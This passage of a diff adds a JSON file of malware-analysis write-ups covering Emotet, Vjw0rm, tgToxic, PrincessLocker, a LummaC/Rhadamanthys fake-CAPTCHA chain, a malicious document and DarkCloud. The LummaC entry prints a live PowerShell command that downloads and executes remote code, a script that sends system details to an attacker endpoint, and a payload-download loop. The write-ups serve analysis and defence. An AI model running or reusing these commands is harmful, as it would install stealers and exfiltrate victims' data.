+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The final figure records the registry value created by the executable and its description."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 11. Registry Key"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/emotet.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/Emotet.pdf",
+    "context": "CISA has documented Emotet as a major phishing-delivered threat. MITRE records its later role as a modular downloader used to deliver additional malware, including TrickBot and IcedID.",
+    "contextSources": [
+      {
+        "label": "CISA: Emotet Malware",
+        "url": "https://www.cisa.gov/news-events/cybersecurity-advisories/aa20-280a"
+      },
+      {
+        "label": "MITRE ATT&CK: Emotet",
+        "url": "https://attack.mitre.org/software/S0367/"
+      }
+    ]
+  },
+  {
+    "title": "VJW0rm",
+    "slug": "vjworm",
+    "coverImage": "/screenshots/vjworm/figure-01.webp",
+    "scopeNote": "The script analyzed below is identified as Vjw0rm in the original report. The Malpedia entry is used to place it within the wider family; it does not document this exact file.",
+    "category": "Malware analysis",
+    "summary": "Vjw0rm is a script-based malware family with JavaScript and VBS variants. This report removes a character-code obfuscation layer from a JavaScript loader, repeats the process on its VBS stage, and exposes commands associated with remote access and surveillance.",
+    "pageCount": 4,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: ec6becf63e601f9160ed615d0d75c877a9cbcb52caa6a7bd1e1542b30d9b3db5"
+          },
+          {
+            "type": "paragraph",
+            "text": "The sample is an obfuscated JavaScript file. A single layer reconstructs characters from arithmetic expressions and character codes. Because the script was written on one line, I first formatted it in CyberChef."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. CyberChef to Beautify"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I then used a small Python script to decode the JavaScript safely. The hard-coded character-code list is omitted here because of its length; the complete script remains in the linked repository."
+          },
+          {
+            "type": "code",
+            "text": "I8h = 0\nchar_codes = [ ]\ndecoded_message = \"\"\n\nfor code in char_codes:\n    char = chr(code - I8h) if (code - I8h) >= 0 else '?'\n    if 0 <= code - I8h <= 0x10FFFF:\n        decoded_message += char\n    else:\n        decoded_message += '?'\n\nprint(decoded_message)"
+          },
+          {
+            "type": "paragraph",
+            "text": "The decoded JavaScript shown in Figure 2 attempts to retrieve a VBS file and execute it when the server returns HTTP 200 and the download succeeds."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Output of Deobfuscated JavaScript."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Figure 3 shows part of the VBS script. It uses character codes to represent ASCII characters, much like the first-stage JavaScript loader."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Obfuscated VBS"
+          },
+          {
+            "type": "paragraph",
+            "text": "I replaced the repeated separators with commas, making the values easier to copy into a Python decoder similar to the first one."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 4. Replacing Strings"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Table 2 shows the relevant part of the Python decoder. The hard-coded character values are omitted because of their length; the complete script remains available in the repository."
+          },
+          {
+            "type": "code",
+            "text": "S7T = 0\nchar_codes = [ ]\ndecoded_message = ''.join(chr(code) for code in char_codes)\nprint(decoded_message)"
+          },
+          {
+            "type": "caption",
+            "text": "Table 2. VBS deobfuscation with Python."
+          },
+          {
+            "type": "paragraph",
+            "text": "Figure 5 shows part of the decoded VBS payload. Visible commands refer to RDP, keylogging, and a command shell, among other capabilities. The complete deobfuscated VBS file is available in the linked repository."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. A snippet of the Deobfuscated VBS"
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/vjworm.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/VJW0rm.pdf",
+    "context": "Malpedia records Vjw0rm as a script-based malware family with related VBS, AutoHotkey, and PowerShell variants. Public references associate the family with remote-access and surveillance functionality.",
+    "contextSources": [
+      {
+        "label": "Malpedia: Vjw0rm",
+        "url": "https://malpedia.caad.fkie.fraunhofer.de/details/win.vjw0rm"
+      }
+    ]
+  },
+  {
+    "title": "tgToxic",
+    "slug": "tgtoxic",
+    "coverImage": "/screenshots/tgtoxic/figure-09.webp",
+    "scopeNote": "The APK analyzed below is identified as tgToxic in the original report. It is not claimed to be one of the exact campaign samples examined by Trend Micro; that research is used only to explain the broader malware family.",
+    "category": "Malware analysis",
+    "summary": "tgToxic is an Android banking trojan associated with fake-app campaigns targeting users in Southeast Asia. It abuses automation frameworks and Android Accessibility access to inspect financial apps, collect device data, and remotely operate an infected phone; this report examines its DexGuard-protected APK.",
+    "pageCount": 9,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: 159a7af39c0d6c2334df77088fe2d545a96d591dbf2b85c373a4a45377f492c4"
+          },
+          {
+            "type": "heading",
+            "text": "Analysis"
+          },
+          {
+            "type": "paragraph",
+            "text": "This was a short practice pass on APK analysis. Detect It Easy identifies the sample as an APK protected with DexGuard."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. D-i-E Analysis on File Type"
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The sample queries operating-system files associated with Chinese manufacturers including Oppo, Vivo, Xiaomi, and Huawei. The purpose of those queries was unclear at this stage of the analysis."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 2. Querying of OS’es"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 3. More Screenshots"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 4. Bigger List"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "Another queried string array, named noUse, contains Pinyin labels. I compiled the visible translations below. The same area is surrounded by requests for an unusually broad set of permissions, including access to SMS messages, battery state, screen state, and other device data."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Another Example"
+          },
+          {
+            "type": "heading",
+            "text": "Pinyin strings and translations"
+          },
+          {
+            "type": "code",
+            "text": "buchangyongyingyongxiezai  补偿应用写载  Compensate Application Write Load\nlianwangkongzhi              联网控制      Network Control\nqingchushuju                 清除数据      Clear Data\nqingchushuju                 清除数据      Clear Data\nquanxianyinsi                权限隐私      Permissions and Privacy\nliuliangguanli               流量管理      Data Traffic Management\nanquanshijian                安全时间      Security Time\ndianchixingneng              电池性能      Battery Performance\nqingchushuju                 清除数据      Clear Data\nwlanliuliangshiyongqingkuan  无线流量使用情况  WLAN Traffic Usage Status\nqingchushuju                 清除数据      Clear Data\ncunchukongjian               存储空间      Storage Space\nquanxianguanli               权限管理      Permission Management\nyingyongsuo                  应用锁        App Lock\nquanxianyinsi                权限隐私      Permissions and Privacy\nyinsitishen                  隐私提醒      Privacy Reminder\ndianchi                      电池          Battery\nshengdianyudianchi           省电与电池    Battery Saver\nziqidong                     自启动        Auto Start\nqingqiuduxie                 请求读写      Request Read/Write\ncunchukongjian               存储空间      Storage Space"
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 6. List of Appearances for “noUse”"
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "These functions appear to target social-media data, although I did not verify their complete behavior."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Functions to Steal Social Media Credentials"
+          },
+          {
+            "type": "paragraph",
+            "text": "The loop shown below may contribute to key generation, but that role was not confirmed."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. 32 Byte Array that loops."
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The function shown in Figure 9 uses AES."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9.Usage of AES Encryption"
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "My working assumption was that the function in Figure 10 converts images to Base64 before sending them to the command-and-control server; I did not verify that behavior in this pass."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Image Stealing"
+          },
+          {
+            "type": "paragraph",
+            "text": "Many other functions remained unexplored. This was my first APK-analysis attempt, and time constraints stopped the investigation here. A later pass with a suitable deobfuscator and controlled Android environment would be needed to verify the remaining code paths."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/tgtoxic.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/tgToxic.pdf",
+    "context": "Trend Micro documented tgToxic campaigns targeting Taiwan, Thailand, and Indonesia from 2022. The malware was embedded in fake applications and used precompiled automation scripts, WebSocket command-and-control, and Android Accessibility access to inspect cryptocurrency wallets, email clients, contacts, SMS messages, and other device data.",
+    "contextSources": [
+      {
+        "label": "Trend Micro: tgToxic targets Southeast Asian Android users",
+        "url": "https://www.trendmicro.com/en_gb/research/23/b/tgtoxic-malware-targets-southeast-asia-android-users.html"
+      },
+      {
+        "label": "Malpedia: tgToxic",
+        "url": "https://malpedia.caad.fkie.fraunhofer.de/details/apk.tgtoxic"
+      }
+    ]
+  },
+  {
+    "title": "PrincessLocker",
+    "slug": "princesslocker",
+    "coverImage": "/screenshots/princesslocker/figure-10.webp",
+    "scopeNote": "The executable below is identified as PrincessLocker. It is not confirmed as the same build examined by Malwarebytes, so that article is used only as background on the family and its in-memory core.",
+    "category": "Malware analysis",
+    "summary": "PrincessLocker is ransomware that encrypts files in the background before opening a Tor-based ransom page. This report focuses on detecting its packed layer, tracing VirtualAlloc, dumping the in-memory payload, and repairing the PE structure for later disassembly.",
+    "pageCount": 7,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "code",
+            "text": "SHA256: dc7ab2e7ed26554a11da51a184e95b01e685b1a2f99c7fc77d54d5966530bf60"
+          },
+          {
+            "type": "heading",
+            "text": "Analysis"
+          },
+          {
+            "type": "paragraph",
+            "text": "Figure 1 checks the sample with PEiD and Detect It Easy. The entropy is low, and both tools report that the file is unpacked."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 1. Checking if File is Packed"
+          },
+          {
+            "type": "paragraph",
+            "text": "I then reviewed the version metadata, file details, and visible strings for suspicious indicators."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 2. File Versions"
+          },
+          {
+            "type": "paragraph",
+            "text": "The next figures capture selected strings and imports that help describe the sample's likely capabilities. IsDebuggerPresent is also imported, although it is not visible in Figure 4."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 3. Example of Included Strings."
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 4. Imports of the File"
+          },
+          {
+            "type": "paragraph",
+            "text": "For dynamic analysis, I opened the sample in x32dbg and set the initial breakpoints shown in Figure 5."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 5. Breakpoints Set"
+          },
+          {
+            "type": "paragraph",
+            "text": "The first VirtualAlloc call stores 00A80000 in EAX. I followed that address in the dump, resumed execution, and watched where subsequent data was allocated."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 6. First VirtualAlloc Hit."
+          },
+          {
+            "type": "paragraph",
+            "text": "The next VirtualAlloc call uses 00A81000. The allocated region now contains data resembling shellcode, with section headers visible farther down."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 6. Data Stored in Memory"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 7. Section Headers in Allocated Memory"
+          },
+          {
+            "type": "paragraph",
+            "text": "Continuing through the VirtualAlloc calls eventually causes the process to terminate itself. I repeated the sequence and dumped the allocated memory before termination."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 8. Example of Strings on Allocated Memory"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The dumped file could not be parsed because its MZ header was missing or corrupted. I replaced that header with one from a known-good file, then corrected the section alignment to account for the different header size."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 9. Replacing corrupted MZ Header."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Shows the section headers after opening the fixed dump on PEBear."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 10. Section Headers on PE-Bear"
+          },
+          {
+            "type": "paragraph",
+            "text": "Because the dump was mapped in memory, I changed each raw address to match its virtual address. I calculated each raw size from the difference between adjacent raw addresses."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "caption",
+            "text": "Figure 11. Fixed Section Headers"
+          },
+          {
+            "type": "paragraph",
+            "text": "After unmapping the file, I reopened it in a hex editor and aligned the sections with the values set in PE-bear. The data needed to begin at 00001000h, so I padded the gap with null bytes. With 16 bytes per row, the recorded adjustment was 33 bytes."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 12. Realigning Section Headers"
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The repaired file can be opened in IDA or Ghidra. Figures 13 and 14 compare the imports and exports of the packed and unpacked payloads."
+          },
+          {
+            "type": "caption",
+            "text": "Figure 13. Packed Exports"
+          },
+          {
+            "type": "caption",
+            "text": "Figure 14. Unpacked Exports"
+          },
+          {
+            "type": "paragraph",
+            "text": "The next step would be to examine the unpacked payload in IDA or Ghidra, or trace it in a debugger to document its functionality."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/princesslocker.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/PrincessLocker%201%20Unpacking.pdf",
+    "context": "Malwarebytes documented PrincessLocker in 2016 and found that its dropper loaded an encrypted core into memory before beginning file encryption. The version they examined also contained an implementation weakness that made decryption possible.",
+    "contextSources": [
+      {
+        "label": "Malwarebytes Labs: PrincessLocker",
+        "url": "https://www.malwarebytes.com/blog/news/2016/11/princess-ransomware"
+      }
+    ]
+  },
+  {
+    "title": "LummaC + Rhadamanthys",
+    "slug": "lummac-rhadamanthys",
+    "coverImage": "/screenshots/lummac-rhadamanthys/figure-01.webp",
+    "scopeNote": "The payloads in the original notes were associated with LummaC and Rhadamanthys. I have not established that they are the same files described in the cited government and CERT reports; those sources are included only for the fake-CAPTCHA delivery pattern.",
+    "category": "Malware analysis",
+    "summary": "This investigation begins with a fake CAPTCHA page and follows a copy-and-run PowerShell chain through its encoded URLs, host infrastructure, downloaded archives, and three Windows payloads associated in the notes with LummaC and Rhadamanthys activity.",
+    "status": "WIP",
+    "pageCount": 13,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "I selected a candidate site from FOFA using the combined body search recorded in the report."
+          },
+          {
+            "type": "code",
+            "text": "body=\"const commandToRun =\" && body=\"setClipboardCopyData\""
+          },
+          {
+            "type": "paragraph",
+            "text": "The site displayed the FakeCAPTCHA prompt shown below."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The copied PowerShell command contains a Base64-encoded URL. A long run of invisible padding before the visible word Cloudflare hides the earlier command text when it is pasted."
+          },
+          {
+            "type": "code",
+            "text": "powershell -w hidden -c $a='aHR0cHM6Ly90bGdybS1yZWRpcmVjdC5pY3UvMS50eHQ=';$b=[Convert]::FromBase64String($a);$c=[System.Text.Encoding]::UTF8.GetString($b);Invoke-Expression (Invoke-WebRequest -Uri $c).Content # Cloudflare"
+          },
+          {
+            "type": "paragraph",
+            "text": "The Base64 value decodes to hxxps://tlgrm-redirect[.]icu/1[.]txt. The retrieved script collects the public IP address, country code, Windows operating-system caption, and current time, then posts that information as JSON to hxxps://tlgrmverif[.]cyou/log.php."
+          },
+          {
+            "type": "code",
+            "text": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nWrite-Host \"Script started\"\n# Скрипт запущен\n\ntry {\n    # Collect system information\n    # Сбор информации о системе\n    $ipInfo = Invoke-RestMethod -Uri \"hxxp://ipinfo[.]io/json\"\n    Write-Host \"IP data received: $ipInfo\"\n    # IP-данные получены\n    $ip = $ipInfo.ip\n    $country = $ipInfo.country\n    $os = (Get-WmiObject Win32_OperatingSystem).Caption\n    Write-Host \"OS: $os, Country: $country\"\n    # ОС: $os, Страна: $country\n\n    # Form initial message data\n    # Формирование данных для начального сообщения\n    $info = @{\n        ip = $ip\n        country = $country\n        flag = \"🌍\"\n        os = $os\n        message = \":rocket: Script execution started successfully.`nEarth IP: $ip`nLocation Country: $country`nSystem Operating system: $os`nTime: $(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')\"\n    }\n\n    # Send initial message\n    # Отправка начального сообщения\n    $infoJson = $info | ConvertTo-Json -Depth 10\n    Invoke-RestMethod -Uri \"hxxps://tlgrmverif[.]cyou/log.php\" -Method POST -Body $infoJson -ContentType \"application/json\"\n    Write-Host \"Initial message sent.\"\n    # Начальное сообщение отправлено.\n} catch {\n    Write-Host \"Error collecting system information: $_\"\n    # Ошибка при сборе информации о системе\n}"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The next stage defines three Base64-encoded resource entries. They decode to hxxps://micropedik[.]in/1.zip, /2.zip, and /3.zip, with the corresponding executable names verify1.exe, verify2.exe, and verify3.exe."
+          },
+          {
+            "type": "code",
+            "text": "# List of resources with new domain micropedik.in\n# Список ресурсов с новым доменом micropedik.in\n$e = @(\n    @{ u = \"aHR0cHM6Ly9taWNyb3BlZGlrLmluLzEuemlw\"; z = \"MS56aXA=\"; x = \"ZXh0cmFjdA==\"; e = \"dmVyaWZ5MS5leGU=\" },\n    # URL: hxxps://micropedik[.]in/1.zip, ZIP Name: 1.zip, Extract Type: extract, EXE: verify1.exe\n    @{ u = \"aHR0cHM6Ly9taWNyb3BlZGlrLmluLzIuemlw\"; z = \"Mi56aXA=\"; x = \"ZXh0cmFjdA==\"; e = \"dmVyaWZ5Mi5leGU=\" },\n    # URL: hxxps://micropedik[.]in/2.zip, ZIP Name: 2.zip, Extract Type: extract, EXE: verify2.exe\n    @{ u = \"aHR0cHM6Ly9taWNyb3BlZGlrLmluLzMuemlw\"; z = \"My56aXA=\"; x = \"ZXh0cmFjdA==\"; e = \"dmVyaWZ5My5leGU=\" }\n    # URL: hxxps://micropedik[.]in/3.zip, ZIP Name: 3.zip, Extract Type: extract, EXE: verify3.exe\n)\n\n# Base64 decoding function\n# Функция декодирования Base64\nfunction d([string]$s) {\n    [System.Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s))\n}"
+          },
+          {
+            "type": "paragraph",
+            "text": "For each entry, the visible loop decodes the URL, archive name, extraction mode, and executable name. It downloads the ZIP into the temporary directory, creates a separate extraction folder, extracts the archive, and reports download and extraction status to the same logging endpoint."
+          },
+          {
+            "type": "code",
+            "text": "# Download, extract, and execute loop\n# Цикл скачивания, распаковки и запуска\n$i = 1\nforeach ($r in $e) {\n    try {\n        $u = d $r.u\n        $z = Join-Path $env:TEMP (d $r.z)\n        $extractFolder = \"extract$i\"\n        # Generate a unique folder name\n        # Формируем имя для каждой распаковки\n        $x = Join-Path $env:TEMP $extractFolder\n        $n = d $r.e\n\n        # Download ZIP file\n        # Скачивание ZIP-файла\n        Write-Host \"Downloading ZIP from $u\"\n        # Скачивание ZIP с $u\n        Invoke-WebRequest -Uri $u -OutFile $z\n\n        if (Test-Path $z) {\n            Write-Host \"ZIP file downloaded: $z\"\n            # ZIP-файл скачан: $z\n            $statusMessage = \":package: ZIP file downloaded successfully: $z\"\n        } else {\n            Write-Host \"Error: ZIP file not downloaded.\"\n            # Ошибка: ZIP-файл не скачан.\n            $statusMessage = \":x: ZIP file not downloaded: $u\"\n            continue\n        }\n\n        # Send download status\n        # Отправка статуса скачивания\n        $info.message = $statusMessage\n        $infoJson = $info | ConvertTo-Json -Depth 10\n        Invoke-RestMethod -Uri \"hxxps://tlgrmverif[.]cyou/log.php\" -Method POST -Body $infoJson -ContentType \"application/json\"\n\n        # Create extraction folder\n        # Создание папки для распаковки\n        if (-not (Test-Path $x)) { New-Item -ItemType Directory -Path $x | Out-Null }\n\n        # Extract ZIP\n        # Распаковка ZIP\n        Add-Type -AssemblyName System.IO.Compression.FileSystem\n        [System.IO.Compression.ZipFile]::ExtractToDirectory($z, $x)\n        Write-Host \"ZIP file extracted to $x\"\n        # ZIP-файл распакован в $x\n        $statusMessage = \":open_file_folder: ZIP file extracted to: $x\"\n\n        # Send extraction status\n        # Отправка статуса распаковки\n        $info.message = $statusMessage\n        $infoJson = $info | ConvertTo-Json -Depth 10\n        Invoke-RestMethod -Uri \"hxxps://tlgrmverif[.]cyou/log.php\" -Method POST -Body $infoJson -ContentType \"application/json\"\n    } catch {\n        Write-Host \"Execution error: $_\"\n        # Ошибка выполнения: $_\n    }\n    $i++\n    # Increment counter for next extraction folder\n    # Увеличиваем счётчик для следующей папки\n}"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The resource table names the three executables, but the loop visible in the supplied PDF stops after extraction-status reporting and does not show a line that launches $n. The report's infrastructure checks also found that most of the referenced domains appeared to resolve to a single IP address at the time of analysis."
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": []
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The following figures record the content retrieved from the host."
+          },
+          {
+            "type": "heading",
+            "text": "Contents of 1.zip"
+          },
+          {
+            "type": "heading",
+            "text": "VirusTotal result for verify1.exe"
+          }
+        ]
+      },
+      {
+        "number": 7,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "VirusTotal result for WinSparkle.dll"
+          },
+          {
+            "type": "paragraph",
+            "text": "Initial PEStudio and Detect It Easy results are shown below."
+          },
+          {
+            "type": "heading",
+            "text": "Contents of verify2.zip"
+          },
+          {
+            "type": "heading",
+            "text": "VirusTotal result and first submission date for verify2.exe"
+          }
+        ]
+      },
+      {
+        "number": 8,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "PEStudio and Detect It Easy results for verify2.exe"
+          },
+          {
+            "type": "heading",
+            "text": "Contents of payload3.zip"
+          }
+        ]
+      },
+      {
+        "number": 9,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "VirusTotal result for verify3.exe"
+          },
+          {
+            "type": "heading",
+            "text": "PEStudio and Detect It Easy results for verify3.exe"
+          }
+        ]
+      },
+      {
+        "number": 10,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "This unpacking section remains incomplete."
+          },
+          {
+            "type": "heading",
+            "text": "Unpacking verify1.exe"
+          },
+          {
+            "type": "paragraph",
+            "text": "The import address table, exports, and resources are empty and need to be remapped."
+          }
+        ]
+      },
+      {
+        "number": 11,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The final figure shows the file after the import address table was repaired."
+          }
+        ]
+      },
+      {
+        "number": 12,
+        "blocks": []
+      },
+      {
+        "number": 13,
+        "blocks": []
+      }
+    ],
+    "localPdf": "/source-pdfs/lummac-rhadamanthys.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/LummaC%2CRhadamanthys%20WIP.pdf",
+    "context": "Fake-CAPTCHA and ClickFix campaigns replace a software exploit with a social-engineering instruction that tells the visitor to copy and run a command. Government and CERT research has documented this delivery pattern leading to information stealers including Lumma and Rhadamanthys.",
+    "contextSources": [
+      {
+        "label": "Israel National Digital Agency: ShadowCaptcha campaign",
+        "url": "https://www.gov.il/BlobFolder/news/shadowcaptch-campaign/en/From%20CAPTCHA%20to%20Full-System%20Compromise%20Inside%20the%20ShadowCaptcha%20Global%20Cybercrime%20Campaign.pdf"
+      },
+      {
+        "label": "CERT-AGID: fake CAPTCHA Lumma campaign",
+        "url": "https://cert-agid.gov.it/news/analisi-di-una-campagna-lumma-stealer-con-falso-captcha-condotta-attraverso-domino-italiano-compromesso/"
+      }
+    ]
+  },
+  {
+    "title": "Malicious document",
+    "slug": "malicious-document",
+    "coverImage": "/screenshots/malicious-document/figure-07.webp",
+    "scopeNote": "No malware-family attribution is made for this document chain. The article follows only the file formats, hashes, embedded objects, and executable content recovered from the supplied artifacts.",
+    "category": "Malware analysis",
+    "summary": "This report dissects a document chain whose extensions do not match its underlying file types: a DOCX that opens as a ZIP archive, embedded RTF objects, a payload presented as a PDF, and a DLL reached later in the chain.",
+    "pageCount": 6,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Recorded file hashes"
+          },
+          {
+            "type": "code",
+            "text": "PO-SCSP24090838.docx  897ee7659b61315c82b5d89f9a7d4297f2840b54da61efb9ae543f35e2517f63\nAustria.rtf              a2987f63f96d725c2e95d3133a150716208382f06abedd07b93c4249374d82cf\nAdobeID.pdf              447fdc076abf331b88f87809ee194cd1c3634d0556339c9711d61adcdc2c01cf\nAustria.rtf.bin          2a2dc8f2ce00edf7cfecbeb4affd36833e300c42df27a9495c5daf70a4c6537c"
+          },
+          {
+            "type": "code",
+            "text": "CVE attempted to Exploit:\nCVE-2023-36884\nCVE 2018-0802\nCVE 2017-1882"
+          },
+          {
+            "type": "heading",
+            "text": "File information"
+          },
+          {
+            "type": "paragraph",
+            "text": "The .docx extension is misleading: the magic bytes identify the file as a ZIP archive."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "oleid results"
+          }
+        ]
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Unpacking the DOCX archive"
+          },
+          {
+            "type": "heading",
+            "text": "rtfobj results for Austria.rtf"
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Extracting the embedded RTF objects"
+          },
+          {
+            "type": "paragraph",
+            "text": "The object presented with a .pdf extension is an executable."
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The other embedded object appears to use an .ADL extension; its role was not confirmed in these notes."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "DLL information"
+          },
+          {
+            "type": "paragraph",
+            "text": "This section remains incomplete."
+          },
+          {
+            "type": "heading",
+            "text": "Following VirtualAlloc"
+          },
+          {
+            "type": "paragraph",
+            "text": "Following VirtualAlloc appeared to expose unpacked data, but the original notes stop before identifying what had been recovered."
+          }
+        ]
+      }
+    ],
+    "localPdf": "/source-pdfs/malicious-document.pdf",
+    "sourceUrl": "https://github.com/SherwynB/LearningJournalFiles/blob/main/Folder%20of%20Files/MalRE/Maldoc.pdf",
+    "context": "A DOCX file is a ZIP-based package containing XML and, in some cases, embedded objects. File extensions can be misleading, so document triage also checks signatures, container contents, relationships, and embedded data before deciding what each recovered file contains.",
+    "contextSources": []
+  },
+  {
+    "title": "DarkCloud",
+    "slug": "darkcloud",
+    "coverImage": "/screenshots/darkcloud/figure-09.webp",
+    "scopeNote": "The sample analyzed below is identified as DarkCloud. It is not the exact sample or campaign described by Broadcom; that source is used only for family-level background.",
+    "category": "Malware analysis",
+    "summary": "DarkCloud is an information stealer capable of collecting browser data, files, screenshots, and keystrokes. This report traces process injection into MSBuild.exe, dumps the injected PE, and inspects the resulting Visual Basic payload and clear-text configuration.",
+    "pageCount": 8,
+    "pages": [
+      {
+        "number": 1,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "Tracing process injection"
+          },
+          {
+            "type": "code",
+            "text": "MD5: 5537D725807584D2B92E993A1B5F5430"
+          },
+          {
+            "type": "paragraph",
+            "text": "After the initial breakpoints were set, VirtualAlloc reserved memory in the target process. WriteProcessMemory immediately followed, with lpBuffer pointing to data written into the newly allocated region."
+          },
+          {
+            "type": "paragraph",
+            "text": "This sequence is consistent with staging code for process injection: memory is allocated, then a payload buffer is written into it. Here, the lpBaseAddress passed to WriteProcessMemory matched the address returned by VirtualAlloc. The report records lpBuffer as the source of the payload, either from the current process or from another loaded buffer."
+          }
+        ]
+      },
+      {
+        "number": 2,
+        "blocks": []
+      },
+      {
+        "number": 3,
+        "blocks": [
+          {
+            "type": "heading",
+            "text": "WriteProcessMemory parameters"
+          },
+          {
+            "type": "paragraph",
+            "text": "The lpBuffer parameter points to the source data being copied into the memory allocated by VirtualAlloc."
+          }
+        ]
+      },
+      {
+        "number": 4,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "The current register state shows RSI pointing to MSBuild.exe, which was already running. I had not yet set process-creation breakpoints such as CreateProcessA, CreateProcessW, or CreateProcessInternalW."
+          },
+          {
+            "type": "heading",
+            "text": "Writing into MSBuild.exe"
+          }
+        ]
+      },
+      {
+        "number": 5,
+        "blocks": [
+          {
+            "type": "paragraph",
+            "text": "WriteProcessMemory is called again with an lpBuffer beginning with the 4D 5A MZ signature, indicating that an executable is being copied into MSBuild.exe. System Informer shows the image at base address 0x400000. In the captured call, lpBaseAddress points to 0x401000 for the next write."
+          },
+          {
+            "type": "paragraph",
+            "text": "I saved the relevant memory region from System Informer to create a dump for further inspection."
+          }
+        ]
+      },
+      {
+        "number": 6,
+        "blocks": [
+          {
